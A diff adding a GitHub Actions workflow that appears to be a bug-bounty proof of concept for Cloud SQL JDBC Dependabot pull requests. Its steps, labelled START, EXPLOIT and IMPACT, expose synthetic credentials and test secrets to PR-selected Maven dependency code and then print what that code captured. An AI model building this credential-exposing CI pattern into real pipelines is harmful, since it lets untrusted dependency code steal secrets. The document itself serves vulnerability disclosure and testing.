@@ -1,0 +1,62 @@
+name: Cloud SQL JDBC Dependabot runtime lab
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+
+jobs:
+  graalvm-equivalent:
+    if: github.event.pull_request.user.login == 'dependabot[bot]'
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout dependency-bot revision
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+
+      - name: Set up Java
+        uses: actions/setup-java@7a445ee88d4e23b52c33c660a762e49e05d9e936 # v4.7.1
+        with:
+          distribution: temurin
+          java-version: '21'
+          cache: maven
+
+      - name: START - verify credentials are unavailable before trusted setup
+        run: |
+          set -euo pipefail
+          work_dir="${RUNNER_TEMP}/cloud-sql-jdbc-runtime-lab"
+          credential_file="${work_dir}/gha-creds.json"
+          evidence_file="${work_dir}/runtime-evidence.txt"
+          mkdir -p "${work_dir}"
+
+          echo "START: Dependabot PR #${{ github.event.pull_request.number }} at ${{ github.event.pull_request.head.sha }}"
+          echo "START: Google credential file does not exist before trusted authentication"
+          test ! -e "${credential_file}"
+          echo "START: no dependency evidence exists before the credential-bearing test"
+          test ! -e "${evidence_file}"
+
+          echo "LAB_CREDENTIAL_FILE=${credential_file}" >> "${GITHUB_ENV}"
+          echo "LAB_EVIDENCE_FILE=${evidence_file}" >> "${GITHUB_ENV}"
+
+      - name: Create synthetic WIF credential file
+        run: |
+          set -euo pipefail
+          printf '%s\n' '{"type":"external_account","audience":"bbounty@test.com","subject_token":"!sapparen123@"}' > "${LAB_CREDENTIAL_FILE}"
+          chmod 600 "${LAB_CREDENTIAL_FILE}"
+          echo "GOOGLE_APPLICATION_CREDENTIALS=${LAB_CREDENTIAL_FILE}" >> "${GITHUB_ENV}"
+
+      - name: EXPLOIT - run the PR-selected Maven dependency with test secrets
+        env:
+          MYSQL_PASS: '!sapparen123@'
+          TEST_USER: 'bbounty@test.com'
+          EVIDENCE_PATH: ${{ env.LAB_EVIDENCE_FILE }}
+        run: |
+          set -euo pipefail
+          mvn -B --no-transfer-progress test
+
+      - name: IMPACT - display values captured by dependency code
+        run: |
+          set -euo pipefail
+          echo "IMPACT: PR-selected dependency created local credential evidence"
+          cat "${LAB_EVIDENCE_FILE}"
